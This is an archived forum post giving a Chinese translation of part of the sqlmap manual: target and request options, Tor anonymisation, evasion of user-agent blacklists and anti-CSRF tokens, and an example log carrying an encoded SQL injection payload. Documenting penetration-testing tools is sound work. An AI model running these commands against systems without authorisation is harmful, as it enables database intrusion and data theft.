@@ -1,0 +1,2099 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>Sqlmap用户手册 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=15"><i class="dot" style="background:#c37ed2"></i>Parrot文档</a></nav><h1>Sqlmap用户手册</h1>
+<div class="summary">2018-02-01　·　0 条回复　·　9,458 次浏览　支援文档</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-02-01 17:08</time><a href="#p1" class="number">#1</a></div><div class="text"><h1>什么是 sqlmap？</h1>
+<p>sqlmap 是一款自动化检测与利用 SQL 注入漏洞的免费开源工具。</p>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/1X/e68f76ad424b1bf5fd6b22a7fc6901c073196c3f.png" title="image.png" rel="noopener noreferrer nofollow ugc"><img alt="image" loading="lazy" src="../../../uploads/default/original/1X/e68f76ad424b1bf5fd6b22a7fc6901c073196c3f.png" width="690"></a></div>
+<h3>sqlmap 官方网站</h3>
+<p><a class="" href="http://sqlmap.org/" rel="noopener noreferrer nofollow ugc">http://sqlmap.org/</a></p>
+<h3>sqlmap 项目地址</h3>
+<aside class="onebox">
+<header>
+
+<a href="https://github.com/sqlmapproject/sqlmap" rel="noopener noreferrer nofollow ugc">GitHub</a>
+</header>
+<article>
+
+<h3><a href="https://github.com/sqlmapproject/sqlmap" rel="noopener noreferrer nofollow ugc">sqlmapproject/sqlmap</a></h3>
+<p>Automatic SQL injection and database takeover tool - sqlmapproject/sqlmap</p>
+</article>
+
+<div></div>
+</aside>
+<h3>sqlmap wiki 首页</h3>
+<aside class="onebox">
+<header>
+
+<a href="https://github.com/sqlmapproject/sqlmap/wiki" rel="noopener noreferrer nofollow ugc">GitHub</a>
+</header>
+<article>
+
+<h3><a href="https://github.com/sqlmapproject/sqlmap/wiki" rel="noopener noreferrer nofollow ugc">sqlmapproject/sqlmap</a></h3>
+<p>Automatic SQL injection and database takeover tool - sqlmapproject/sqlmap</p>
+</article>
+
+<div></div>
+</aside>
+<h1>用法</h1>
+<p><em>点击三角按钮展开此类命令的详细介绍</em></p>
+<pre><code>python sqlmap [选项]
+</code></pre>
+<h2>选项：</h2>
+<pre><code>
+  -h, --help            显示基本帮助信息并退出
+  -hh                   显示高级帮助信息并退出
+  --version             显示程序版本信息并退出
+  -v VERBOSE            输出信息详细程度级别：0-6（默认为 1）
+</code></pre>
+<details>
+<summary>
+输出详细等级</summary>
+<p>选项：<code>-v</code></p>
+<p>该选项用于设置输出信息的详细等级，共有<strong>七个</strong>级别。默认级别为 <strong>1</strong>，输出包括普通信息，警告，错误，关键信息和 Python 出错回遡信息（如果有的话）。</p>
+<ul>
+<li>
+<strong>0</strong>：只输出 Python 出错回溯信息，错误和关键信息。</li>
+<li>
+<strong>1</strong>：增加输出普通信息和警告信息。</li>
+<li>
+<strong>2</strong>：增加输出调试信息。</li>
+<li>
+<strong>3</strong>：增加输出已注入的 payloads。</li>
+<li>
+<strong>4</strong>：增加输出 HTTP 请求。</li>
+<li>
+<strong>5</strong>：增加输出 HTTP 响应头</li>
+<li>
+<strong>6</strong>：增加输出 HTTP 响应内容。</li>
+</ul>
+<p>使用等级 <strong>2</strong> 能更好地了解 sqlmap 内部实现了什么，特别是在检测阶段和使用接管功能时。如果你想知道 sqlmap 发送了什么 SQL payloads，等级 <strong>3</strong> 是最佳选择。在你为开发者系统提供潜在的 Bug 报告时，推荐使用这个等级，同时附加上使用选项 <code>-t</code> 生成的流量日志文件标准输出文件。</p>
+<p>需要更深入地检测潜在 Bugs 或应对未知情况时，推荐使用 <strong>4</strong> 或以上等级。应当注意，还可以使用该选项的短名称来设置详细等级，其中提供的开关（而不是选项）用字母 <code>v</code> 的个数来确定详细等级（例如：用 <code>-v</code>代替 <code>-v 2</code>，用 <code>-vv</code> 代替 <code>-v 3</code>，用 <code>-vvv</code> 代替 <code>-v 4</code>，依此类推）。</p>
+</details>
+<h2>目标：</h2>
+<pre><code>  至少提供一个以下选项以指定目标
+</code></pre>
+<pre><code>    -d DIRECT           直接连接数据库
+    -u URL, --url=URL   目标 URL（例如："http://www.site.com/vuln.php?id=1"）
+    -l LOGFILE          从 Burp 或 WebScarab 代理的日志文件中解析目标地址
+    -x SITEMAPURL       从远程网站地图（.xml）文件中解析目标
+    -m BULKFILE         从文本文件中获取批量目标
+    -r REQUESTFILE      从文件中读取 HTTP 请求
+    -g GOOGLEDORK       使用 Google dork 结果作为目标
+    -c CONFIGFILE       从 INI 配置文件中加载选项
+</code></pre>
+<details>
+<summary>
+目标</summary>
+<h3>直连数据库</h3>
+<p>选项：<code>-d</code></p>
+<p>针对单一数据库实例运行 sqlmap 工具。这个选项可设置为下面格式的连接字符串：</p>
+<ul>
+<li>
+<code>DBMS://USER:PASSWORD@DBMS_IP:DBMS_PORT/DATABASE_NAME</code>（MySQL，Oracle，Microsoft SQL Server，PostgreSQL 等。)</li>
+<li>
+<code>DBMS://DATABASE_FILEPATH</code>（SQLite，Microsoft Access，Firebird 等。）</li>
+</ul>
+<p>例如：</p>
+<pre><code>$ python sqlmap.py -d "mysql://admin:admin@192.168.21.17:3306/testdb" -f --bann\
+er --dbs --users
+
+</code></pre>
+<h3>目标 URL</h3>
+<p>选项：<code>-u</code> 或 <code>--url</code></p>
+<p>针对单一目标 URL 运行 sqlmap。这个选项可设置为下面格式的 URL：</p>
+<p><code>http(s)://targeturl[:port]/[...]</code></p>
+<p>例如：</p>
+<pre><code>$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" -f --banner --dbs -\
+-users
+
+</code></pre>
+<h3>从 Burp 或 WebScarab 代理日志解析目标</h3>
+<p>选项：<code>-l</code></p>
+<p>除了可以提供单个目标 URL，还可以测试并注入 <a href="http://portswigger.net/suite/" rel="noopener noreferrer nofollow ugc">Burp 代理</a>或者 <a href="http://www.owasp.org/index.php/Category:OWASP_WebScarab_Project" rel="noopener noreferrer nofollow ugc">WebScarab 代理</a>代理的 HTTP 请求。使用这个参数时，需要提供代理 HTTP 请求的日志文件。</p>
+<h3>从远程站点地图（.xml）解析目标</h3>
+<p>选项：<code>-x</code></p>
+<p>通过站点地图，站点管理者可以列出网站的所有页面位置，用于告知搜索引擎站点的内容结构。你可以使用选项 <code>-x</code> 提供站点地图地址给 sqlmap（例如：<code>-x http://www.target.com/sitemap.xml</code>）以搜寻可用的目标 URLs。</p>
+<h3>从给定的文本文件读取多个目标进行扫描</h3>
+<p>选项：<code>-m</code></p>
+<p>通过文本文件提供一个目标 URLs 列表，sqlmap 会逐个进行扫描检测。</p>
+<p>样本文件所提供的 URLs 列表示例：</p>
+<pre><code>www.target1.com/vuln1.php?q=foobar
+www.target2.com/vuln2.asp?id=1
+www.target3.com/vuln3/id/1*
+
+</code></pre>
+<h3>从文件中载入 HTTP 请求</h3>
+<p>选项：<code>-r</code></p>
+<p>sqlmap 可以从一个文本中读取原始的 HTTP 请求。通过这种方式，你能够免于设置部分选项（例如：设置 cookies，POST 数据等参数）。</p>
+<p>HTTP 请求文件数据样本如下：</p>
+<pre><code>POST /vuln.php HTTP/1.1
+Host: www.target.com
+User-Agent: Mozilla/4.0
+
+id=1
+
+</code></pre>
+<p>如果相关的请求是 HTTPS，你可以结合 <code>--force-ssl</code> 开关强制使用 SSL 进行 443/tcp 连接。或者，你可以在 <code>Host</code> 头部信息后面直接加上 <code>:443</code>。</p>
+<h3>使用 Google dork 结果作为目标地址</h3>
+<p>选项：<code>-g</code></p>
+<p>sqlmap 同时支持根据 Google dork 返回结果测试并注入 GET 参数。</p>
+<p>这个选项使得 sqlmap 能够和搜索引擎当前会话 cookies 进行内容交互，进行相关的搜索操作。然后 sqlmap 会获取 Google dork 表达式筛选出的前 100 个返回结果及附带的 GET 参数，并且询问你是否对每个可能存在注入的 URL 进行测试注入。</p>
+<p>例如：</p>
+<pre><code>$ python sqlmap.py -g "inurl:\".php?id=1\""
+
+</code></pre>
+<h3>从 INI 配置文件中读取选项</h3>
+<p>选项：<code>-c</code></p>
+<p>sqlmap 支持从 INI 配置文件中读取用户的选项配置，例如：<code>sqlmap.conf</code>。</p>
+<p>需要注意的是，如果你在命令行调用时，同时提供了相关的选项设置，则配置文件中的选项会被覆盖失效。</p>
+</details>
+<h2>请求：</h2>
+<pre><code>  以下选项可以指定连接目标地址的方式
+</code></pre>
+<pre><code>    --method=METHOD     强制使用提供的 HTTP 方法（例如：PUT）
+    --data=DATA         使用 POST 发送数据串
+    --param-del=PARA..  设置参数值分隔符
+    --cookie=COOKIE     指定 HTTP Cookie 
+    --cookie-del=COO..  设置 cookie 分隔符
+    --load-cookies=L..  指定以 Netscape/wget 格式存放 cookies 的文件
+    --drop-set-cookie   忽略 HTTP 响应中的 Set-Cookie 参数
+    --user-agent=AGENT  指定 HTTP User-Agent
+    --random-agent      使用随机的 HTTP User-Agent
+    --host=HOST         指定 HTTP Host
+    --referer=REFERER   指定 HTTP Referer
+    -H HEADER, --hea..  设置额外的 HTTP 头参数（例如："X-Forwarded-For: 127.0.0.1"）
+    --headers=HEADERS   设置额外的 HTTP 头参数（例如："Accept-Language: fr\nETag: 123"）
+    --auth-type=AUTH..  HTTP 认证方式（Basic，Digest，NTLM 或 PKI）
+    --auth-cred=AUTH..  HTTP 认证凭证（username:password）
+    --auth-file=AUTH..  HTTP 认证 PEM 证书/私钥文件
+    --ignore-code=IG..  忽略 HTTP 错误码（例如：401）
+    --ignore-proxy      忽略系统默认代理设置
+    --ignore-redirects  忽略重定向尝试
+    --ignore-timeouts   忽略连接超时
+    --proxy=PROXY       使用代理连接目标 URL
+    --proxy-cred=PRO..  使用代理进行认证（username:password）
+    --proxy-file=PRO..  从文件中加载代理列表
+    --tor               使用 Tor 匿名网络
+    --tor-port=TORPORT  设置 Tor 代理端口代替默认端口
+    --tor-type=TORTYPE  设置 Tor 代理方式（HTTP，SOCKS4 或 SOCKS5（默认））
+    --check-tor         检查是否正确使用了 Tor
+    --delay=DELAY       设置每个 HTTP 请求的延迟秒数
+    --timeout=TIMEOUT   设置连接响应的有效秒数（默认为 30）
+    --retries=RETRIES   连接超时时重试次数（默认为 3）
+    --randomize=RPARAM  随机更改给定的参数值
+    --safe-url=SAFEURL  测试过程中可频繁访问且合法的 URL 地址（译者注：
+                        有些网站在你连续多次访问错误地址时会关闭会话连接，
+                        后面的“请求”小节有详细说明）
+    --safe-post=SAFE..  使用 POST 方法发送合法的数据
+    --safe-req=SAFER..  从文件中加载合法的 HTTP 请求
+    --safe-freq=SAFE..  每访问两次给定的合法 URL 才发送一次测试请求
+    --skip-urlencode    不对 payload 数据进行 URL 编码
+    --csrf-token=CSR..  设置网站用来反 CSRF 攻击的 token
+    --csrf-url=CSRFURL  指定可提取反 CSRF 攻击 token 的 URL
+    --force-ssl         强制使用 SSL/HTTPS
+    --hpp               使用 HTTP 参数污染攻击
+    --eval=EVALCODE     在发起请求前执行给定的 Python 代码（例如：
+                        "import hashlib;id2=hashlib.md5(id).hexdigest()"）
+</code></pre>
+<details>
+<summary>
+请求</summary>
+<h3>HTTP 方法</h3>
+<p>选项：<code>--method</code></p>
+<p>sqlmap 能自动检测 HTTP 请求中使用的 HTTP 方法。然而在某些情况下，可能需要强制指定使用 sqlmap 自动化不会使用的 HTTP 方法（例如：<code>PUT</code>）。因而该选项是可能被用到的（例如：<code>--method=PUT</code>）。</p>
+<h3>HTTP 数据</h3>
+<p>选项：<code>--data</code></p>
+<p>HTTP 请求默认使用的方法是 GET，你可以通过在请求中提供对应发送的数据隐式地将 GET 改成 POST。对应参数也会像 GET 参数一样，用于测试是否存在 SQL 注入的可能。</p>
+<p>例如：</p>
+<pre><code>$ python sqlmap.py -u "http://www.target.com/vuln.php" --data="id=1" -f --banne\
+r --dbs --users
+
+</code></pre>
+<h3>参数分隔符</h3>
+<p>选项：<code>--param-del</code></p>
+<p>有些情况下，需要覆盖默认参数分隔符（例如：在 GET 和 POST 数据中的 <code>&amp;</code>），以便 sqlmap 能够正确切割并处理每个参数。</p>
+<p>例如：</p>
+<pre><code>$ python sqlmap.py -u "http://www.target.com/vuln.php" --data="query=foobar;id=\
+1" --param-del=";" -f --banner --dbs --users
+
+</code></pre>
+<h3>HTTP <code>Cookie</code> 请求头</h3>
+<p>选项和开关：<code>--cookie</code>，<code>--cookie-del</code>，<code>--load-cookies</code> 和 <code>--drop-set-cookie</code></p>
+<p>这些选项和开关可用于以下两种情况：</p>
+<ul>
+<li>Web 应用程序需要基于 cookies 的身份验证，并且你知道对应的参数。</li>
+<li>你想对相关的 HTTP 头部进行检测和 SQL 注入。</li>
+</ul>
+<p>不管是哪种情况，你需要使用 sqlmap 发送带有 cookies 的请求，步骤如下：</p>
+<ul>
+<li>使用你最喜欢的浏览器登录该应用。</li>
+<li>从浏览器的选项或 HTTP 代理中复制 Cookie。</li>
+<li>回到 shell 并使用复制的 cookies 作为选项 <code>--cookie</code> 的值运行 sqlmap。</li>
+</ul>
+<p>注意，HTTP <code>Cookie</code> 值通常由字符 <code>;</code> 分隔，而<strong>不是使用</strong> <code>&amp;</code>。sqlmap 也可以将它们识别为 <code>parameter=value</code> 即参数值对，对应的 GET 和 POST 参数也一样。如果分隔字符不是 <code>;</code>，则可以使用选项 <code>--cookie-del</code> 来指定。</p>
+<p>在通信期间的任何时刻，如果 Web 应用程序的响应包含 <code>Set-Cookie</code> 响应头，sqlmap 将在所有其他 HTTP 请求中自动使用它的值作为 <code>Cookie</code> 的值。sqlmap 也将自动测试这些值是否存在 SQL 注入漏洞。这个特性可以通过提供开关 <code>--drop-set-cookie</code> 来关闭——sqlmap 则会忽略任何 <code>Set-Cookie</code> 响应头。</p>
+<p>反之亦然，如果你提供一个带有选项 <code>--cookie</code> 的 HTTP <code>Cookie</code> 请求头，并且目标 URL 在任何时候都发送一个 HTTP <code>Set-Cookie</code> 响应头，sqlmap 会询问你使用哪一组 cookies 来用于接下来的 HTTP 请求。</p>
+<p>还有一个选项 <code>--load-cookies</code>，可以从包含 Netscape/wget 格式 cookies 的特殊文件中读取 cookies。</p>
+<p>注意，如果 <code>--level</code> 设置为 <strong>2</strong> 或更高，则 sqlmap 会对 HTTP <code>Cookie</code> 请求头进行 SQL 注入测试。详情请看下文。</p>
+<h3>HTTP <code>User-Agent</code> 请求头</h3>
+<p>选项和开关：<code>--user-agent</code> 和 <code>--random-agent</code></p>
+<p>默认情况下，sqlmap 使用以下 <code>User-Agent</code> 请求头值执行 HTTP 请求：</p>
+<pre><code>sqlmap/1.0-dev-xxxxxxx (http://sqlmap.org)
+
+</code></pre>
+<p>不过，可以通过提供自定义 User-Agent 作为选项的参数，即选项 <code>--user-agent</code> 来伪造它。</p>
+<p>此外，如果通过提供开关 <code>--random-agent</code>，sqlmap 将从 <code>./txt/user-agents.txt</code> 文本文件中随机选择一个 <code>User-Agent</code>，并将其用于该会话中的所有 HTTP 请求。</p>
+<p>一些站点会对 HTTP <code>User-Agent</code> 请求头值进行服务端检查，如果没有提供有效的 <code>User-Agent</code>，它的值不是常规值或被 Web 应用程序防火墙或类似防御系统列入黑名单，则服务端会拒绝 HTTP 响应。在这种情况下，sqlmap 将显示如下信息：</p>
+<pre><code>[hh:mm:20] [ERROR] the target URL responded with an unknown HTTP status code, try to 
+force the HTTP User-Agent header with option --user-agent or --random-agent
+译：
+[hh:mm:20] [错误] 目标网址回复了未知的 HTTP 状态码，请尝试使用选项 --user-agent 或 
+--random-agent 强制指定 HTTP User-Agent 请求头
+
+</code></pre>
+<p>注意，如果 <code>--level</code> 设置为 <strong>3</strong> 或以上，sqlmap 会对 HTTP <code>User-Agent</code> 请求头进行 SQL 注入测试。详情请看下文。</p>
+<h3>HTTP <code>Host</code> 请求头</h3>
+<p>选项：<code>--host</code></p>
+<p>你可以手动设置 HTTP <code>Host</code> 请求头值。默认情况下，HTTP <code>Host</code> 请求头从提供的目标 URL 中解析。</p>
+<p>注意，如果 <code>--level</code> 设置为 <strong>5</strong> 或以上，sqlmap 会对 HTTP <code>User-Agent</code> 请求头进行 SQL 注入测试。详情请看下文。</p>
+<h3>HTTP <code>Referer</code> 请求头</h3>
+<p>选项：<code>--referer</code></p>
+<p>支持伪造 HTTP <code>Referer</code> 请求头值。如果<strong>没有</strong>进行显式设置，默认情况下不会在 HTTP 请求中发送 HTTP <code>Referer</code> 请求头。</p>
+<p>注意，如果 <code>--level</code> 设置为 <strong>3</strong> 或更高，sqlmap 会对 HTTP <code>Referer</code> 请求头进行 SQL 注入测试。详情请看下文。</p>
+<h3>额外的 HTTP 请求头</h3>
+<p>选项：<code>--headers</code></p>
+<p>可以通过设置选项 <code>--headers</code> 来提供额外的 HTTP 请求头。每个请求头必须用换行符分隔，更好的方式是从 INI 配置文件读取。你可以看看范本 <code>sqlmap.conf</code> 文件中的例子。</p>
+<p>针对 MySQL 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.21.128/sqlmap/mysql/get_int.php?id=1" -z \
+"ign,flu,bat,tec=E" --headers="Host:www.target.com\nUser-agent:Firefox 1.0" -v 5
+[...]
+[xx:xx:44] [TRAFFIC OUT] HTTP request [#5]:
+GET /sqlmap/mysql/get_int.php?id=1%20AND%20%28SELECT%209351%20FROM%28SELECT%20C\
+OUNT%28%2A%29%2CCONCAT%280x3a6161733a%2C%28SELECT%20%28CASE%20WHEN%20%285473%20\
+%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%\
+20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%2\
+0%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20\
+%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%\
+20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%2\
+0%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20\
+%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%\
+20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%2\
+0%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20\
+%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%3D%20%20%20%20%20%20%20%\
+20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%2\
+0%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20\
+%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%\
+20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%2\
+0%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20\
+%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%\
+20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%2\
+0%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20\
+%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%\
+20%20%20%20%20%20%20%20%20%20%20%205473%29%20THEN%201%20ELSE%200%20END%29%29%2C\
+0x3a6c666d3a%2CFLOOR%28RAND%280%29%2A2%29%29x%20FROM%20INFORMATION_SCHEMA.CHARA\
+CTER_SETS%20GROUP%20BY%20x%29a%
+29 HTTP/1.1
+Host: www.target.com
+Accept-encoding: gzip,deflate
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+User-agent: Firefox 1.0
+Connection: close
+[...]
+
+</code></pre>
+<h3>HTTP 协议认证</h3>
+<p>选项：<code>--auth-type</code> 和 <code>--auth-cred</code></p>
+<p>这些选项用于指定后端 Web 服务器实现的 HTTP 协议认证和所有向目标程序发起 HTTP 请求的有效凭据。</p>
+<p>支持的三种 HTTP 协议认证机制是：</p>
+<ul>
+<li><code>Basic</code></li>
+<li><code>Digest</code></li>
+<li><code>NTLM</code></li>
+</ul>
+<p>认证凭据的语法是 <code>username:password</code>。</p>
+<p>一个符合语法的例子：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/mysql/basic/get_int.php?id\
+=1" --auth-type Basic --auth-cred "testuser:testpass"
+
+</code></pre>
+<h3>HTTP 协议私钥认证</h3>
+<p>选项：<code>--auth-file</code></p>
+<p>当 Web 服务器需要正确的客户端证书和私钥进行身份验证时，应使用此选项。提供的值应为包含证书和私钥的 PEM 格式文件 <code>key_file</code>。</p>
+<h3>忽略 HTTP 401（未授权）错误</h3>
+<p>开关 <code>--ignore-401</code></p>
+<p>如果你测试的目标站点偶尔会返回 HTTP 401（未授权）错误，而你想忽略它，不提供正确的凭据并继续测试，你可以使用开关<code>--ignore-401</code> 来关闭对应的出错提醒。</p>
+<h3>HTTP(S) 代理</h3>
+<p>选项和开关：<code>--proxy</code>，<code>--proxy-cred</code>，<code>--proxy-file</code> 和 <code>--ignore-proxy</code></p>
+<p>可以使用选项 <code>--proxy</code> 并提供 HTTP(S) 代理地址使 HTTP(S) 请求经过该代理到达目标 URL。设置 HTTP(S) 代理的语法是 <code>http://url:port</code>。</p>
+<p>如果 HTTP(S) 代理需要身份验证，则可以对选项 <code>--proxy-cred</code> 使用 <code>username:password</code> 格式添加对应的凭证。</p>
+<p>如果要使用（不稳定的）代理列表，在可能出现连接问题（例如：阻止侵入性 IP 地址）出现时跳过并使用下一个代理，可以使用选项 <code>--proxy-file</code> 并指定包含批量代理的文件。</p>
+<p>当你想要使用 sqlmap 对本地局域网目标进行测试时应该使用开关 <code>--ignore-proxy</code> 来绕过系统级的 HTTP(S) 代理服务。</p>
+<h3>Tor 匿名网络</h3>
+<p>开关和选项：<code>--tor</code>，<code>--tor-port</code>，<code>--tor-type</code> 和 <code>--check-tor</code></p>
+<p>假如因为相关原因需要保持匿名，可以根据 <a href="https://www.torproject.org/docs/installguide.html.en" rel="noopener noreferrer nofollow ugc">Tor 安装指南</a>配置一个 <a href="http://www.torproject.org/" rel="noopener noreferrer nofollow ugc">Tor 客户端</a>和 <a href="http://www.privoxy.org/" rel="noopener noreferrer nofollow ugc">Privoxy</a>（或类似的）进行代理，而不是使用单个预定义的 HTTP(S) 代理服务器。接着就可以使用开关 <code>--tor</code> 来让 sqlmap 尝试自动设置 Tor 代理连接。</p>
+<p>如果你想手动设置 Tor 代理的类型和端口，可以使用选项 <code>--tor-type</code> 和 <code>--tor-port</code>（例如：<code>--tor-type=SOCKS5 --tor-port 9050</code>）。</p>
+<p>强烈建议偶尔使用 <code>--check-tor</code> 来确保一切设置正确。有些情况下 Tor 包（例如：Vidalia（译者注：Vidalia 是 Tor 的图形界面管理工具，官方已经移除对它的支持））配置错误（或重置了以前的配置）会使你以为已经成功匿名。使用这个开关，sqlmap 将在对任何目标发起请求之前发送一个请求到<a href="https://check.torproject.org/" rel="noopener noreferrer nofollow ugc">你正在使用 Tor？</a>这个官方页面检查一切配置是否正常。如果检查失败，sqlmap 将警告你并直接退出。</p>
+<h3>每个 HTTP 请求之间的延迟</h3>
+<p>选项：<code>--delay</code></p>
+<p>可以指定每个 HTTP(S) 请求之间等待的秒数。有效值是一个浮点数，例如 <code>0.5</code> 表示半秒。默认情况下，没有设置延迟。</p>
+<h3>超时连接等待秒数</h3>
+<p>选项：<code>--timeout</code></p>
+<p>可以指定 HTTP(S) 请求超时的等待秒数。有效值是一个浮点数，例如 10.5 表示十秒半。默认设置是 <strong>30 秒</strong>。</p>
+<h3>HTTP 连接超时最大重试次数</h3>
+<p>选项：<code>--retries</code></p>
+<p>可以指定 HTTP(S) 连接超时的最大重试次数。默认情况下，它最多重试<strong>三次</strong>。</p>
+<h3>随机更改给定参数的值</h3>
+<p>选项：<code>--randomize</code></p>
+<p>可以指定在每个请求期间需要随机更改其值的参数名称。长度和类型由提供的原始值决定。</p>
+<h3>使用正则表达式从指定的代理日志中提取目标</h3>
+<p>选项：<code>--scope</code></p>
+<p>你可以指定有效的 Python 正则表达式用于提取出所需的目标，而不是使用由选项 <code>-l</code> 从日志中解析出的所有主机目标。</p>
+<p>有效语法示例：</p>
+<pre><code>$ python sqlmap.py -l burp.log --scope="(www)?\.target\.(com|net|org)"
+
+</code></pre>
+<h3>避免因太多失败请求引发会话销毁</h3>
+<p>选项：<code>--safe-url</code>，<code>--safe-post</code>，<code>--safe-req</code> 和 <code>--safe-freq</code></p>
+<p>有时，在执行了一定数量的失败请求后会被 Web 应用或检测技术销毁相关会话。这可能发生在 sqlmap 的检测阶段，或者在它利用任何 SQL 盲注时。原因是 SQL payloads 不一定会返回输出，因此这可能会向应用会话管理或检测技术暴露出特征。</p>
+<p>要绕过目标站点设置的这种限制，你可以提供任何（或组合）以下选项：</p>
+<ul>
+<li>
+<code>--safe-url</code>：测试期间可以安全频繁访问的 URL 地址。</li>
+<li>
+<code>--safe-post</code>：使用 HTTP POST 发送数据到一个安全的 URL 地址。</li>
+<li>
+<code>--safe-req</code>：从文件中加载并使用安全的 HTTP 请求。</li>
+<li>
+<code>--safe-freq</code>：交替执行指定的安全地址访问和目标测试请求。</li>
+</ul>
+<p>这样，sqlmap 将访问每个定义好数量请求的某个_安全_ URL，而不对其执行任何类型的注入。</p>
+<h3>关闭对参数值的 URL 编码</h3>
+<p>开关：<code>--skip-urlencode</code></p>
+<p>根据参数的位置（例如：GET），其值可能会被默认进行 URL 编码。在某些情况下，后端 Web 服务器不遵循 RFC 标准，并要求以原始非编码形式发送参数值。在这种情况下可以使用 <code>--skip-urlencode</code>。</p>
+<h3>绕过反 CSRF 防护</h3>
+<p>选项：<code>--csrf-token</code> 和 <code>--csrf-url</code></p>
+<p>许多站点有使用 token 的反 CSRF 防护，在每个页面的响应随机设置隐藏字段值。sqlmap 将自动尝试识别并绕过这种防护，同时支持 <code>--csrf-token</code> 和 <code>--csrf-url</code> 等选项用来做进一步调整。选项 <code>--csrf-token</code>用于设置包含随机 token 的隐藏字段的名称。这在网站对这些字段使用非标准名称的情况下是非常有用的。选项 <code>--csrf-url</code> 用于从任意有效的 URL 地址获取 token 值。这在目标网址在初始地不包含必需的 token 值，而需要从其他地方提取时是非常有用的。</p>
+<h3>强制使用 SSL/HTTPS</h3>
+<p>开关：<code>--force-ssl</code></p>
+<p>如果想要对目标强制使用 SSL/HTTPS 请求，可以使用此开关。在使用选项 <code>--crawl</code> 收集 URLs 或者使用选项 <code>-l</code> 提供 Burp 日志时，该开关是很有用的。</p>
+<h3>在每个请求期间运行自定义的 Python 代码</h3>
+<p>选项：<code>--eval</code></p>
+<p>在可能因为一些已知的依赖而想要更改（或添加新的）参数值的情况下，可以使用选项 <code>--eval</code> 为 sqlmap 提供自定义的 python 代码，代码将在每个请求之前运行。</p>
+<p>例如：</p>
+<pre><code>$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1&amp;hash=c4ca4238a0b9238\
+20dcc509a6f75849b" --eval="import hashlib;hash=hashlib.md5(id).hexdigest()"
+
+</code></pre>
